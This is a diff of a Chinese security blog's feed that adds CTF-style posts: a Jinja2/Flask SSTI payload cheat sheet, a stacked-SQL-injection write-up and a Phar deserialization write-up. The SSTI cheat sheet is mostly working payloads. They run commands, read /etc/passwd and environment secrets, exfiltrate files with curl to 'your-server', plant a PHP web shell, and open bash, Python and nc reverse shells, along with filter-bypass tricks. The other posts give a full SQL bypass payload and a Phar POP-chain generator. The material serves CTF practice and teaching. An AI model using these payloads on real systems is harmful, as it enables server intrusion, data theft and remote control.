+    <title>SSTI漏洞</title>
+    <url>/2026/05/24/SSTI%E6%BC%8F%E6%B4%9E/</url>
+    <content><![CDATA[常用注入模块
+查找所需模块对应位置（编号）
+构造payload
+
+1. 文件读取&#123;&#123;&quot;&quot;.__class__.__mro__[1].__subclasses__()[79][&quot;get_data&quot;](0,&quot;/etc/passwd&quot;)&#125;&#125;
+2. 内建函数eval&#123;&#123;&quot;&quot;.__class__.__bases__[0].__subclasses__()[65].__init__.__globals__[&quot;__builtins__&quot;][&quot;eval&quot;](&quot;__import__(&#x27;os&#x27;).popen(&#x27;cat /etc/passwd&#x27;).read()&quot;)&#125;&#125;
+3. os模块&#123;&#123;&quot;&quot;.__class__.__bases__[0].__subclasses__()[199].__init__.__globals__[&#x27;os&#x27;].popen(&quot;ls -l /opt&quot;).read()&#125;&#125;
+4. importlib类&#123;&#123;[].__class__.__base__.__subclasses__()[69][&quot;load_module&quot;](&quot;os&quot;)[&quot;popen&quot;](&quot;ls -l /opt&quot;).read()&#125;&#125;
+5. linecache函数&#123;&#123;[].__class__.__base__.__subclasses__()[191].__init__.__globals__[&#x27;linecache&#x27;][&#x27;os&#x27;].popen(&#x27;ls -l /&#x27;).read()&#125;&#125;
+6. subprocess.Popen类&#123;&#123;[].__class__.__base__.__subclasses__()[200](&quot;ls /&quot;,shell=True,stdout=-1).communicate()[0].strip()&#125;&#125;
+
+7.利用Flask的配置对象 config&#123;&#123;config.__class__.__init__.__globals__[&#x27;os&#x27;].popen(&#x27;whoami&#x27;).read()&#125;&#125;
+
+8.利用Flask的url_for函数&#123;&#123;url_for.__globals__.os.popen(&#x27;whoami&#x27;).read()&#125;&#125;
+9. 利用lipsum模块读取文件lipsum.__globals__.__builtins__.__import__(&#x27;os&#x27;).popen(&#x27;ls&#x27;).read()
+SSTI绕过技巧1. 绕过过滤双大括号当服务器过滤了 &#123;&#123;` 和 `&#125;&#125; 时，可以使用 Jinja2 的 &#123;% ... %&#125; 语句块配合 print 来执行：
+&#123;&#123;print(&quot;&quot;.__class__.__mro__[1].__subclasses__()[79].get_data(0,&quot;/etc/passwd&quot;))&#125;&#125;
+
+若 print 也被过滤，可利用 if 判断做盲注：
+&#123;&#123;if &quot;&quot;.__class__.__mro__[1].__subclasses__()[79].get_data(0,&quot;/etc/passwd&quot;)%&#125;yes&#123;&#123;endif&#125;&#125;
+
+2. 无回显SSTI（Blind SSTI）当执行结果不直接回显到页面时，需要通过带外方式（OOB）获取数据：
+DNSlog &#x2F; HTTP外带：
+&#123;&#123;&quot;&quot;.__class__.__bases__[0].__subclasses__()[199].__init__.__globals__[&#x27;os&#x27;].popen(&#x27;curl http://your-server/$(cat /flag)&#x27;).read()&#125;&#125;
+
+写入Web目录：
+&#123;&#123;&quot;&quot;.__class__.__bases__[0].__subclasses__()[199].__init__.__globals__[&#x27;os&#x27;].popen(&#x27;echo &lt;?php system($_GET[1]);?&gt; &gt; /var/www/html/shell.php&#x27;).read()&#125;&#125;
+
+时间盲注检测：
+&#123;&#123;if &quot;&quot;.__class__.__mro__[2].__subclasses__()[79].get_data(0,&quot;/etc/passwd&quot;).startswith(&quot;root&quot;)%&#125;&#125;&#123;&#123;print(&quot;found&quot;)&#125;&#125;&#123;&#123;endif&#125;&#125;
+
+反弹Shell：
+# 攻击机监听：nc -lvnp 4444# SSTI payload - 方法一：bash反弹&#123;&#123;config.__class__.__init__.__globals__[&#x27;os&#x27;].popen(&#x27;bash -c &quot;bash -i &gt;&amp; /dev/tcp/your-ip/4444 0&gt;&amp;1&quot;&#x27;).read()&#125;&#125;# 方法二：Python反弹&#123;&#123;config.__class__.__init__.__globals__[&#x27;os&#x27;].popen(&#x27;python3 -c &quot;import os,socket,subprocess;s=socket.socket();s.connect((\&quot;your-ip\&quot;,4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\&quot;/bin/sh\&quot;,\&quot;-i\&quot;])&quot;&#x27;).read()&#125;&#125;# 方法三：nc反弹&#123;&#123;config.__class__.__init__.__globals__[&#x27;os&#x27;].popen(&#x27;nc 攻击机ip 4444 -e /bin/sh&#x27;).read()&#125;&#125;
+
+3. getitem绕过中括号过滤当 [] 被过滤时，使用 __getitem__() 方法替代：
+&#123;&#123;&quot;&quot;.__class__.__mro__.__getitem__(1).__subclasses__().__getitem__(79)&#125;&#125;
+
+&#123;&#123;&quot;&quot;.__class__.__bases__.__getitem__(0).__subclasses__().__getitem__(199).__init__.__globals__.__getitem__(&quot;os&quot;).popen.__getitem__(&quot;read&quot;)&#125;&#125;
+
+4. request请求绕过单双引号过滤当引号被过滤时，通过 request 对象从外部传入参数：
+GET参数传递：
+&#123;&#123;&quot;&quot;.__class__.__bases__.__getitem__(0).__subclasses__().__getitem__(199).__init__.__globals__.__getitem__(request.args.p).popen(request.args.cmd).read()&#125;&#125;# URL: ?p=os&amp;cmd=whoami
+
+Cookie传递（适合参数被记录的情况）：
+&#123;&#123;&quot;&quot;.__class__.__bases__.__getitem__(0).__subclasses__().__getitem__(199).__init__.__globals__.__getitem__(request.cookies.p).popen(request.cookies.cmd).read()&#125;&#125;
+
+request.values传多参数：
+&#123;&#123;&quot;&quot;.__class__.__bases__.__getitem__(0).__subclasses__().__getitem__(199).__init__.__globals__.__getitem__(request.values.a).popen(request.values.b).read()&#125;&#125;
+
+5. 过滤器绕过下划线过滤当 _ 被过滤时，利用 attr() 过滤器配合十六进制编码绕过：
+&#123;&#123;&quot;&quot;|attr(&quot;\x5f\x5fclass\x5f\x5f&quot;)|attr(&quot;\x5f\x5fbases\x5f\x5f&quot;)|attr(&quot;\x5f\x5fgetitem\x5f\x5f&quot;)(0)&#125;&#125;
+
+其中 \x5f 是下划线 _ 的十六进制编码。
+也可结合 request 传入属性名：
+&#123;&#123;&quot;&quot;|attr(request.args.a)&#125;&#125;# URL: ?a=__class__
+
+6. 中括号绕过点过滤当 . 被过滤时，完全使用 [] 加字符串来访问属性和方法：
+&#123;&#123;&quot;&quot;[&quot;__class__&quot;][&quot;__bases__&quot;][0][&quot;__subclasses__&quot;]()&#125;&#125;
+
+&#123;&#123;&quot;&quot;[&quot;__class__&quot;][&quot;__mro__&quot;][1][&quot;__subclasses__&quot;]()[199][&quot;__init__&quot;][&quot;__globals__&quot;][&quot;os&quot;][&quot;popen&quot;](&quot;whoami&quot;)[&quot;read&quot;]()&#125;&#125;
+
+7. 绕过关键字过滤当特定关键字（如 class、base、mro 等）被过滤时，使用字符串拼接：
+&#123;&#123;&quot;&quot;|attr(&quot;__cla&quot;+&quot;ss__&quot;)|attr(&quot;__ba&quot;+&quot;ses__&quot;)[0]&#125;&#125;
+
+十六进制编码：
+&#123;&#123;&quot;&quot;|attr(&quot;\x5f\x5f\x63\x6c\x61\x73\x73\x5f\x5f&quot;)&#125;&#125;
+
+base64编码配合eval：
+&#123;&#123;&quot;&quot;.__class__.__bases__[0].__subclasses__()[65].__init__.__globals__[&quot;__builtins__&quot;][&quot;eval&quot;](&quot;__import__(&#x27;os&#x27;).popen(&#x27;whoami&#x27;).read()&quot;)&#125;&#125;
+
+Jinja2 字符串拼接操作符：利用 Jinja2 特有的 ~ 符号进行字符串拼接：
+&#123;%set a=&quot;__cla&quot;%&#125;&#123;%set b=&quot;ss__&quot;%&#125;&#123;&#123;a~b&#125;&#125;
+完整示例：
+&#123;%set a=&quot;__cla&quot;%&#125;&#123;%set b=&quot;ss__&quot;%&#125;&#123;&#123;&quot;&quot;|attr(a~b)|attr(&quot;__bases__&quot;)[0]&#125;&#125;
+
+使用过滤器变形还原：利用模板引擎内置的过滤器将字符串变形后再恢复：
+# reverse 过滤器反转字符串&#123;%set a=&quot;__ssalc__&quot;|reverse%&#125;&#123;&#123;a&#125;&#125;  # __ssalc__ 是 __class__ 的反写 &#123;%set a=&quot;__claee__&quot;|replace(&quot;ee&quot;,&quot;ss&quot;)%&#125;&#123;&#123;a&#125;&#125;  # __class__ 是 __claee__ 的变形# 完整利用示例&#123;%set cls=&quot;__ssalc__&quot;|reverse%&#125;&#123;&#123;&quot;&quot;|attr(cls)|attr(&quot;__bases__&quot;)&#125;&#125;&#123;%set a=&quot;__claee__&quot;|replace(&quot;ee&quot;,&quot;ss&quot;)%&#125;&#123;&#123;&quot;&quot;|attr(a)|attr(&quot;__bases__&quot;)&#125;&#125;
+利用 Python 内置 chr() 函数：通过 chr() 函数用 ASCII 码生成字符：
+# 获取 chr 函数&#123;%set chr=url_for.__globals__[&#x27;__builtins__&#x27;].chr%&#125;&#123;&#123;&quot;&quot;[chr(95)%2bchr(95)%2bchr(99)%2bchr(108)%2bchr(97)%2bchr(115)%2bchr(115)%2bchr(95)%2bchr(95)]&#125;&#125;
+
+8. Length过滤器绕过数字过滤当数字被过滤时，利用 |length 过滤器生成数字：
+# 生成数字 1&#123;%set a=(dict(a=1)|length)%&#125;# 生成数字 2&#123;%set b=(dict(a=1,b=1)|length)%&#125;# 以此类推，通过拼接不同数量的字典键来生成任意数字
+
+利用字符串长度：
+&#123;%set one=(dict(a=1)|length)%&#125;           # 1&#123;%set two=(dict(a=1,b=1)|length)%&#125;        # 2&#123;%set three=(dict(a=1,b=1,c=1)|length)%&#125;  # 3
+
+组合数字：
+&#123;%set one=(dict(a=1)|length)%&#125;&#123;%set zero=(self|length)%&#125;               # 当self长度为0时&#123;%set ten=(one~zero)|int%&#125;               # 字符串拼接后再转int得到10
+9. 获取config文件相关内容除了直接使用 &#123;config&#125;&#125; 外，还有其他方式获取 Flask 配置：
+通过self获取config：
+&#123;&#123;self.__init__.__globals__[&quot;current_app&quot;].config&#125;&#125;
+
+通过get_flashed_messages获取：
+&#123;&#123;get_flashed_messages.__globals__[&quot;current_app&quot;].config&#125;&#125;
+
+通过url_for获取：
+&#123;&#123;url_for.__globals__[&quot;current_app&quot;].config&#125;&#125;
+
+遍历config中的敏感信息：
+&#123;&#123;config.__dict__&#125;&#125;
+
+&#123;%for k,v in config.items()%&#125;&#123;%k&#125;&#125;:&#123;%v&#125;&#123;%endfor%&#125;
+
+通过__init__获取全局变量中的config：
+&#123;&#123;&quot;&quot;.__class__.__bases__[0].__subclasses__()[65].__init__.__globals__[&quot;current_app&quot;].config&#125;&#125;
+10.读取环境变量的方法&#123;&#123;config.__class__.__init__.__globals__[&#x27;os&#x27;].environ&#125;&#125;
+&#123;&#123;cycler.__init__.__globals__.os.environ.FLAG&#125;&#125;
+&#123;&#123;lipsum.__globals__.os.environ.FLAG&#125;&#125;
+&#123;&#123;url_for.__globals__.os.environ.FLAG&#125;&#125;
+&#123;&#123;get_flashed_messages.__globals__.os.environ.FLAG&#125;&#125;
+11关用内置open函数读取文件&#123;%set a=dict(config=1)|join%&#125;&#123;%set b=dict(__class__=1)|join%&#125;&#123;%set c=dict(__init__=1)|join%&#125;&#123;%set d=dict(__globals__=1)|join%&#125;              &#123;%set i=dict(__getitem__=1)|join%&#125;&#123;%set e=dict(__builtins__=1)|join%&#125;&#123;%set f=dict(open=1)|join%&#125;&#123;%set g=dict(flag=1)|join%&#125;&#123;%set h=dict(read=1)|join%&#125;&#123;&#123;config|attr(b)|attr(c)|attr(d)|attr(i)(e)|attr(i)(f)(g)|attr(h)()&#125;&#125;
+构造空格执行cat flag&#123;%set a=dict(config=1)|join%&#125;&#123;%set b=dict(__class__=1)|join%&#125;&#123;%set c=dict(__init__=1)|join%&#125;&#123;%set d=dict(__globals__=1)|join%&#125;&#123;%set i=dict(__getitem__=1)|join%&#125;&#123;%set kg=lipsum|string|attr(i)(9)%&#125;#构造空格&#123;%set l=dict(cat=1)|join%&#125;&#123;%set m=dict(flag=1)|join%&#125;&#123;%set o=l~kg~m%&#125;&#123;%set e=dict(os=1)|join%&#125;&#123;%set f=dict(popen=1)|join%&#125;&#123;%set h=dict(read=1)|join%&#125;&#123;&#123;config|attr(b)|attr(c)|attr(d)|attr(i)(e)|attr(f)(o)|attr(h)()&#125;&#125;
+
+
+
+
+
+
+
+
+]]></content>
+      <tags>
+        <tag>SSTI</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>[强网杯 2019]随便注(堆叠注入+PREPARE/EXECUTE+CONCAT拼接字符串 绕过)</title>
+    <url>/2026/06/03/%5B%E5%BC%BA%E7%BD%91%E6%9D%AF%202019%5D%E9%9A%8F%E4%BE%BF%E6%B3%A8(%E5%A0%86%E5%8F%A0%E6%B3%A8%E5%85%A5+PREPARE-EXECUTE+CONCAT%E6%8B%BC%E6%8E%A5%E5%AD%97%E7%AC%A6%E4%B8%B2%20%E7%BB%95%E8%BF%87)/</url>
+    <content><![CDATA[题目描述查看题目页面源码
+信息收集测试基本注入输入 1，返回正常查询结果：
+array(2) &#123;  [0]=&gt; string(1) &quot;1&quot;  [1]=&gt; string(7) &quot;hahahah&quot;&#125;
+
+说明查询返回两列数据。
+尝试闭合输入 1&#39; 产生报错：
+
+确认是 MariaDB，单引号字符型注入。尝试闭合：
+1&#x27;#
+
+成功返回正常结果。
+发现 WAF 过滤尝试 UNION SELECT 时发现存在关键词过滤：
+
+过滤了：select、update、delete、drop、insert、where 以及 .（点号），大小写不敏感。
+这就意味着常规的联合查询注入（UNION SELECT）无法直接使用。
+尝试绕过 SELECT 过滤注释绕过1&#x27; union SEL/**/ECT 1,2#
+
+结果：语法错误，MariaDB 不识别 SEL/**/ECT。
+双 URL 编码1&#x27; union %2553%2545%254c... 
+
+结果：PHP 只解码一次，SQL 层面收到的是 %53%45... 字符串，未执行。
+数组绕过?inject[]=1&#x27; union select 1,2#
+
+结果：preg_match() 收到数组返回 false 绕过了过滤，但 SQL 查询也因数组参数报错。
+堆叠注入既然 UNION SELECT 走不通，试试堆叠注入（Stacked Injection）——PHP 可能使用了 mysqli_multi_query() 来支持多条 SQL 语句执行。
+查看表名
+成功！页面输出：有两张表：words 和 1919810931114514（纯数字表名）。
+查看表结构查看 words 表：
+1&#x27;;desc words#
+
+查看 1919810931114514 表（数字表名需用反引号包裹）：
+
+关键发现：1919810931114514 表中有一个 flag 字段！
+读取 flag绕过 SELECT 的最终方案select 被过滤，但我们可以在堆叠注入中用字符串拼接+预编译执行绕过：
+1&#x27;;SET @sql=concat(&#x27;SE&#x27;,&#x27;LECT flag FROM `1919810931114514`&#x27;);PREPARE s FROM @sql;EXECUTE s;#
+
+
+原理
+concat(&#39;SE&#39;,&#39;LECT ...&#39;) — 将关键词 SELECT 拆成 &#39;SE&#39; 和 &#39;LECT...&#39; 两部分拼接，绕过 preg_match 对 select 的检测
+PREPARE s FROM @sql — 将拼接好的 SQL 字符串预编译为一个语句
+EXECUTE s — 执行预编译语句，等同于执行 SELECT flag FROM \1919810931114514`&#96;
+反引号包裹表名 — 纯数字表名必须用反引号引用，否则 MariaDB 会解析为数字常量
+
+拿到 Flag
+Flag: DASCTF{cda20879-8082-4d93-a8a0-f959f5a93373} ✅
+知识点总结
+
+
+技术
+说明
+
+
+
+堆叠注入
+利用 mysqli_multi_query() 执行多条 SQL 语句，用 ; 分隔
+
+
+PREPARE&#x2F;EXECUTE
+MySQL&#x2F;MariaDB 的预编译执行机制，可动态执行拼接的 SQL
+
+
+CONCAT 字符串拼接
+拆分敏感关键词绕过正则过滤
+
+
+DESC 查看表结构
+替代 SHOW COLUMNS FROM，同样可查看字段信息
+
+
+反引号包裹
+纯数字表名、特殊字符表名需用反引号转义
+
+
+]]></content>
+      <tags>
+        <tag>解题wp</tag>
+        <tag>sql注入</tag>
+        <tag>堆叠注入</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>[SWPUCTF 2018]SimplePHP(Phar反序列化)</title>
+    <url>/2026/05/19/%5BSWPUCTF%202018%5DSimplePHP,par%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/</url>
+    <content><![CDATA[题目入口打开题目是一个 Bootstrap 导航栏，有三个页面：首页、查看文件、上传文件。页面底部有一个注释 &lt;!--flag is in f1ag.php--&gt;，提示 flag 在 f1ag.php 中。
+查看文件的链接是 file.php?file=，参数为空，猜测存在文件包含漏洞。
+源码审计先尝试直接读 file.php 的源码，在 ?file=file.php 中看到它引入了 function.php 和 class.php：
+// file.phpinclude &#x27;function.php&#x27;;include &#x27;class.php&#x27;;ini_set(&#x27;open_basedir&#x27;,&#x27;/var/www/html/&#x27;);$file = $_GET[&quot;file&quot;] ? $_GET[&#x27;file&#x27;] : &quot;&quot;;if(empty($file)) &#123;    echo &quot;&lt;h2&gt;There is no file to show!&lt;h2/&gt;&quot;;&#125;$show = new Show();if(file_exists($file)) &#123;    $show-&gt;source = $file;    $show-&gt;_show();&#125; else if (!empty($file))&#123;    die(&#x27;file doesn\&#x27;t exists.&#x27;);&#125;
+
+核心逻辑：通过 Show 对象的 _show() 方法来展示文件。继续读 class.php：
+// class.phpclass C1e4r&#123;    public $test;    public $str;    public function __construct($name)    &#123;        $this-&gt;str = $name;    &#125;    public function __destruct()    &#123;        $this-&gt;test = $this-&gt;str;        echo $this-&gt;test;    &#125;&#125;class Show&#123;    public $source;    public $str;    public function __construct($file)    &#123;        $this-&gt;source = $file;   //$this-&gt;source = phar://phar.jpg        echo $this-&gt;source;    &#125;    public function __toString()    &#123;        $content = $this-&gt;str[&#x27;str&#x27;]-&gt;source;        return $content;    &#125;    public function __set($key,$value)    &#123;        $this-&gt;$key = $value;    &#125;    public function _show()    &#123;        if(preg_match(&#x27;/http|https|file:|gopher|dict|\.\.|f1ag/i&#x27;,$this-&gt;source)) &#123;            die(&#x27;hacker!&#x27;);        &#125; else &#123;            highlight_file($this-&gt;source);        &#125;    &#125;    public function __wakeup()    &#123;        if(preg_match(&quot;/http|https|file:|gopher|dict|\.\./i&quot;, $this-&gt;source)) &#123;            echo &quot;hacker~&quot;;            $this-&gt;source = &quot;index.php&quot;;        &#125;    &#125;&#125;class Test&#123;    public $file;    public $params;    public function __construct()    &#123;        $this-&gt;params = array();    &#125;    public function __get($key)    &#123;        return $this-&gt;get($key);    &#125;    public function get($key)    &#123;        if(isset($this-&gt;params[$key])) &#123;            $value = $this-&gt;params[$key];        &#125; else &#123;            $value = &quot;index.php&quot;;        &#125;        return $this-&gt;file_get($value);    &#125;    public function file_get($value)    &#123;        $text = base64_encode(file_get_contents($value));        return $text;    &#125;&#125;
+
+再看看 function.php 中的上传逻辑：
+// function.php 核心逻辑function upload_file_do() &#123;    global $_FILES;    $filename = md5($_FILES[&quot;file&quot;][&quot;name&quot;].$_SERVER[&quot;REMOTE_ADDR&quot;]).&quot;.jpg&quot;;    move_uploaded_file($_FILES[&quot;file&quot;][&quot;tmp_name&quot;],&quot;upload/&quot; . $filename);&#125;function upload_file_check() &#123;    $allowed_types = array(&quot;gif&quot;,&quot;jpeg&quot;,&quot;jpg&quot;,&quot;png&quot;);    $temp = explode(&quot;.&quot;,$_FILES[&quot;file&quot;][&quot;name&quot;]);    $extension = end($temp);    if(in_array($extension,$allowed_types)) &#123;        return true;    &#125;    // ...&#125;
+
+代码分析
+_show() 方法的过滤：正则 /http|https|file:|gopher|dict|\.\.|f1ag/i 阻止了直接读取 f1ag.php，常规的 php://filter 伪协议也会因为 file_exists() 检查失败而无法使用。
+
+__construct 中的注释：//$this-&gt;source = phar://phar.jpg，强烈暗示了 Phar 协议的方向。
+
+Test 类中的 file_get()：直接调用 file_get_contents() 读取任意文件并用 base64_encode() 返回，没有任何过滤，是整个攻击链的终点。
+
+上传限制：只检查后缀名，不检查文件内容，可以上传任意内容的 .jpg &#x2F; .gif &#x2F; .png 文件。这正好可以上传 Phar 文件。
+
+文件名规律：md5(原始文件名 . 客户端IP) . &quot;.jpg&quot;，可预测。
+
+
+POP 链分析从终点往起点倒推：
+
+
+
+步骤
+方法
+触发条件
+作用
+
+
+
+终点
+Test::file_get()
+__get() 调用
+读取任意文件，base64 返回
+
+
+4
+Test::__get(&#39;source&#39;)
+访问不存在的 source 属性
+调用 get(&#39;source&#39;)，$params[&#39;source&#39;] 设为目标文件
+
+
+3
+Show::__toString()
+对象被当作字符串
+$this-&gt;str[&#39;str&#39;]-&gt;source 触发 Test 的 __get
+
+
+2
+C1e4r::__destruct()
+对象销毁
+echo $this-&gt;test 触发 Show 的 __toString
+
+
+起点
+Phar 反序列化
+phar:// 协议解析
+触发 __destruct 启动整条链
+
+
+完整调用链：
+phar://upload/xxx.jpg  → 反序列化 C1e4r 对象  → 销毁时调用 C1e4r::__destruct()  → echo Show 对象 触发 Show::__toString()  → $this-&gt;str[&#x27;str&#x27;]-&gt;source 触发 Test::__get(&#x27;source&#x27;)  → Test::get(&#x27;source&#x27;) 调用 file_get(&#x27;/var/www/html/f1ag.php&#x27;)  → base64_encode(file_get_contents(&#x27;f1ag.php&#x27;))  → 输出 base64 编码的源码
+
+构造 Payload&lt;?phpclass C1e4r&#123;    public $test;    public $str;&#125;class Show&#123;    public $source;    public $str;&#125;class Test&#123;    public $file;    public $params;&#125;// 搭建 POP 链$test = new Test();$test-&gt;params = array(&#x27;source&#x27; =&gt; &#x27;/var/www/html/f1ag.php&#x27;);$show = new Show();$show-&gt;str = array(&#x27;str&#x27; =&gt; $test);$c1e4r = new C1e4r();$c1e4r-&gt;str = $show;// 创建 Phar 文件，伪装成 GIF@unlink(&quot;payload.phar&quot;);@unlink(&quot;payload.jpg&quot;);$phar = new Phar(&quot;payload.phar&quot;);$phar-&gt;startBuffering();$phar-&gt;setStub(&quot;GIF89a&lt;?php __HALT_COMPILER(); ?&gt;&quot;);$phar-&gt;setMetadata($c1e4r);$phar-&gt;addFromString(&quot;test.txt&quot;, &quot;test&quot;);$phar-&gt;stopBuffering();rename(&quot;payload.phar&quot;, &quot;payload.jpg&quot;);
+
+运行前需要关闭 phar.readonly：
+php -d phar.readonly=0 gen_phar.php
+
+利用过程
+上传 payload.jpg（后缀 .jpg 通过扩展名检查），上传后文件路径为 upload/md5(payload.jpg + IP).jpg
+
+通过 file.php?file=phar://upload/&lt;hash&gt;.jpg 触发 Phar 反序列化
+
+POP 链自动执行，页面返回 f1ag.php 的 base64 编码内容
+
+解码得到 flag：
+
+
+PD9waHAgDQoJLy8kYSA9ICdmbGFnezcyODkzNmNiLWUxMTUtNDIyOS1iOTliLTE3ODFjNzc2NDdiMn0nOw0KID8+DQoNCg==
+
+解码后：
+&lt;?php//$a = &#x27;flag&#123;728936cb-e115-4229-b99b-1781c77647b2&#125;&#x27;;?&gt;
+
+总结这道题考察的知识点：
+
+PHP 文件包含漏洞与常见过滤的绕过
+Phar 反序列化的原理与利用条件（phar:// 协议 + file_exists 等文件操作函数触发）
+
+以下文件传入phar://任何文件 可以触发phar反序列化文件存在性检查​​  file_exists(), is_file(), is_dir(), stat() ​​文件内容读取​​  file_get_contents(), fopen(), readfile() ​​文件信息获取​​ filesize(), filectime(), filemtime() ​​目录操作​​ fileatime(), scandir(), opendir() ​​其他文件操作​​ unlink(), copy()
+
+POP 链的构造思想——从危险函数（file_get_contents）倒推，利用各种魔术方法（__destruct → __toString → __get）串联调用链
+上传功能的扩展名绕过（黑名单不严 + 内容不检查）
+
+Phar 反序列化的关键在于：只要有一个能操作文件的函数（file_exists、file_get_contents、include 等）的参数可控，且 Phar 文件能被上传到服务器，就能触发反序列化漏洞。
+]]></content>
+      <tags>
+        <tag>解题wp</tag>
+        <tag>反序列化</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>[HCTF 2018]WarmUp(文件包含绕过)</title>
     <url>/2026/06/02/%5BHCTF%202018%5DWarmUp/</url>
     <content><![CDATA[题目描述进入题目是一个网页，查看页面源码的注释中发现 source.php，访问后得到完整的 PHP 源代码：
@@ -1712,363 +2283,173 @@ DASCTF&#123;5edecbeb-fe51-49ba-9f80-6ed1ce06e32f&#125;
       </tags>
   </entry>
   <entry>
-    <title>PHAR文件结构及其在反序列化漏洞中的利用</title>
-    <url>/2026/05/21/PHAR%E6%96%87%E4%BB%B6%E7%BB%93%E6%9E%84%E5%8F%8A%E5%85%B6%E5%9C%A8%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%BC%8F%E6%B4%9E%E4%B8%AD%E7%9A%84%E5%88%A9%E7%94%A8/</url>
-    <content><![CDATA[一、什么是 PHAR 文件PHAR（PHp ARchive）是 PHP 的原生归档格式，类似于 Java 的 JAR 文件。它将多个 PHP 文件打包成一个文件，方便分发和应用。PHP 5.3 之后内置了 PHAR 支持。
-一个典型的 PHAR 文件包含四个部分：
-┌─────────────────────────┐│         Stub            │  ← PHAR 文件头├─────────────────────────┤│       Manifest          │  ← 元数据（含反序列化攻击面）├─────────────────────────┤│     File Contents       │  ← 被归档的文件内容├─────────────────────────┤│       Signature         │  ← 文件签名（可选）└─────────────────────────┘
-
-二、PHAR 文件结构详解1. Stub（存根）Stub 是 PHAR 文件的最开头部分，是一个 PHP 代码段，当 Phar 文件被 PHP 直接 include 或作为入口文件执行时运行。Stub 的固定格式如下：
-&lt;?php __HALT_COMPILER(); ?&gt;
-
-关键的是 __HALT_COMPILER(); —— 它是一个 PHP 编译器停止标记，告诉 PHP 解析器停止解析后面的内容。Stub 中还可以包含任意内容，因此可以利用这个特征将 PHAR 文件伪装成其他格式，比如：
-// 伪装成 GIFGIF89a&lt;?php __HALT_COMPILER(); ?&gt;// 伪装成 JPEG\xFF\xD8\xFF\xE0&lt;?php __HALT_COMPILER(); ?&gt;// 伪装成 PDF%PDF-1.4&lt;?php __HALT_COMPILER(); ?&gt;// 前面加空格绕过头部校验&lt;?php __HALT_COMPILER(); ?&gt;
-
-PHP 解析 __HALT_COMPILER() 时会跳过该行之后的所有内容，因此 Stub 后面的二进制数据不会被当作 PHP 代码执行。
-Stub 是构造 PHAR 文件的必要部分——没有有效的 Stub，PHP 无法识别该文件为 PHAR 归档。
-2. Manifest（清单）Manifest 是 PHAR 文件的核心元数据区，也是整个漏洞利用的关键所在。它的结构如下：
-┌─────────────────────────────────────┐│  Manifest Length (4 bytes)          │  ← 整个 Manifest 的长度├─────────────────────────────────────┤│  Number of Files (4 bytes)          │  ← 归档内文件数量├─────────────────────────────────────┤│  Version (2 bytes)                  │  ← PHAR 版本号（API version）├─────────────────────────────────────┤│  Global Phar Bitmap (4 bytes)       │  ← 全局标志位├─────────────────────────────────────┤│  Metadata Length (4 bytes)          │  ← Metadata 序列化后的长度├─────────────────────────────────────┤│  Metadata (serialized data)         │  ← ⚠️ 反序列化攻击面！├─────────────────────────────────────┤│  File Entry 1: Filename Length      ││  File Entry 1: Filename             ││  File Entry 1: File Header...       │├─────────────────────────────────────┤│  File Entry 2: ...                  │└─────────────────────────────────────┘
-
-Metadata 字段是关键：当 PHP 通过 phar:// 协议访问 PHAR 文件时，无论使用的是 file_get_contents()、file_exists() 还是 include，PHP 都会自动将 Manifest 中的 Metadata 字段反序列化。
-也就是说，攻击者可以在构建 PHAR 文件时，将一个精心构造的 PHP 对象序列化后写入 Metadata 字段，当目标代码通过 phar:// 协议访问该文件时，这个对象就会被自动反序列化，从而触发 POP 链。
-Metadata 是构造反序列化 PHAR 文件的必要部分——没有 Metadata，就不会有反序列化触发点。
-3. File Contents（文件内容区）存储归档中的实际文件内容，每个文件在 Manifest 中都有对应的 File Entry 描述其文件名、大小、压缩方式、权限等信息。
-至少一个文件是构造 PHAR 文件的必要部分——PHAR 归档必须包含至少一个文件条目，否则 PHP 会将其视为无效归档。
-4. Signature（签名）PHAR 文件的末尾有 8 字节的签名标记：
-signature (可变长度) + format (4 bytes) + magic (4 bytes)
-
-签名类型（format）：
-
-
-
-值
-算法
-
-
-
-1
-MD5
-
-
-2
-SHA1
-
-
-3
-SHA256
-
-
-4
-SHA512
-
-
-Magic 固定为 GBMB，即 \x47\x42\x4d\x42。
-需要注意的是，签名并非必须的。Phar::stopBuffering() 时如果不主动设置签名，或者手动构造 PHAR 文件时省略签名部分，PHP 依然可以正常解析。
-三、构造PHAR反序列化文件的必要部分使用 PHP 内置的 Phar 类构造一个用于反序列化漏洞利用的 PHAR 文件，需要四个必要步骤，对应 PHAR 文件的四个核心结构：
-&lt;?php// 确保 phar.readonly = Off（运行: php -d phar.readonly=0 gen.php）$phar = new Phar(&#x27;exploit.phar&#x27;);$phar-&gt;startBuffering();$phar-&gt;addFromString(&#x27;dummy.txt&#x27;, &#x27;&#x27;);          // 必要：至少一个文件$phar-&gt;setMetadata($maliciousPayload);          // 必要：恶意序列化数据$phar-&gt;setStub(&quot;&lt;?php __HALT_COMPILER(); ?&gt;&quot;); // 必要：有效存根$phar-&gt;stopBuffering();?&gt;
-
-各部分在漏洞利用中的作用：
-
-
-
-代码
-对应结构
-为什么必要
-
-
-
-new Phar()
-—
-创建 PHAR 对象，开始构建
-
-
-startBuffering()
-—
-启动缓冲，允许在写入前修改
-
-
-addFromString()
-File Contents
-PHAR 归档必须包含至少一个文件，否则解析失败
-
-
-setMetadata()
-Manifest → Metadata
-核心：将恶意对象序列化后存入 Metadata，触发反序列化的源头
-
-
-setStub()
-Stub
-必须包含 __HALT_COMPILER();，否则 PHP 不识别为 PHAR
-
-
-stopBuffering()
-Signature
-完成写入并生成签名，使文件成为完整有效的 PHAR
-
-
-运行生成命令：
-php -d phar.readonly=0 gen_phar.php
-
-生成后的 exploit.phar 可以根据需要重命名为 exploit.jpg、exploit.gif 等，绕过只检查后缀的上传限制。
-四、PHAR 反序列化漏洞原理核心问题当 PHP 通过 phar:// 协议读取文件时，phar_stream_open() 内部会调用 phar_parse_metadata() 函数，该函数对 Manifest 中的 Metadata 使用 unserialize() 进行反序列化。
-// PHP 内核中的简化逻辑（位于 ext/phar/phar.c）phar_entry_info *phar_get_entry_info(phar_archive_data *phar, ...) &#123;    // ...    phar-&gt;metadata = php_var_unserialize(phar-&gt;metadata);  // ← 自动反序列化    // ...&#125;
-
